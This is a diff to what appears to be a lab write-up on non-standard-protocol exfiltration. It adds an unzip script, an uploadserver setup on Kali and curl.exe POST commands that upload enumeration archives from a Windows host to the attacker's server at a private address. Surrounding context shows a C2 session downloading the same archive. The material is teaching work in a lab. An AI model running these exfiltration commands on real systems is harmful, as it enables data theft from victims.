@@ -245,6 +245,14 @@ tar -xzvf enum_out.tar.gz -C ~/Desktop/tar_output/
 https://github.com/user-attachments/assets/e086b57d-f137-43eb-98a9-56611279a4f2
 
 # Task 4: Non-Standard Protocol Exfiltration
+### To make unzipping the files easier, I wrote a script to unzip all zip files into the desired folders:
+```
+#!/bin/bash
+unzip enum_out_7z.zip -d /home/champuser/Desktop/7z_output/
+unzip enum_output_pscompress.zip -d /home/champuser/Desktop/pscompress_output/
+cabextract enum_output.cab -d /home/champuser/Desktop/cab_output/
+tar -xzvf enum_out.tar.gz -C /home/champuser/Desktop/tar_output/
+```
 
 ## DNS
 ### DNS exfiltration works by encoding file data into DNS query subdomains. The data rides inside legitimate-looking DNS traffic.
@@ -277,19 +285,29 @@ command (SESSION) 1> shell
 ```
 command (SESSION) 1> download C:\\temp\\archives\\enum_out.tar.gz /home/kali/Desktop/
 ```
+### Demo Video
+
 ## HTTP
 ### Attackers use POST requests, which are built to send data from a client to a server, to upload large chunks of stolen files or compressed archives to an external C2 server.
-* There are a couple different ways to exfiltrate across HTTP, I will be using uploadserver which is python based and requires Windows' Powershell `Invoke-RestMode` command.
+* There are a couple different ways to exfiltrate across HTTP, I will be using uploadserver which is python based and requires Windows' Powershell.
 
 **On Kali, download and start uploadserver:**
 ```
-pip3 install uploadserver
+sudo apt update && sudo apt install pipx -y
+pipx install uploadserver
 cd ~/Desktop
-python3 -m uploadserver 8080
+uploadserver 8080
 ```
 
 **On Windows, POST the files using Powershell:**
 ```
-Invoke-RestMethod -Uri "http://10.0.17.39:8080/upload" -Method POST -InFile "C:\temp\archives\enum_out.tar.gz" -ContentType "multipart/form-data"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output_pscompress.zip"
+curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output.cab"
 ```
 **Verify on Kali that the files land in whatever directory you launched uploadserver from (Desktop):**
+<img width="500" height="190" alt="image" src="https://github.com/user-attachments/assets/659b0119-23a1-4a59-b07c-0d62c7237f74" />
+
+
+### Demo Video
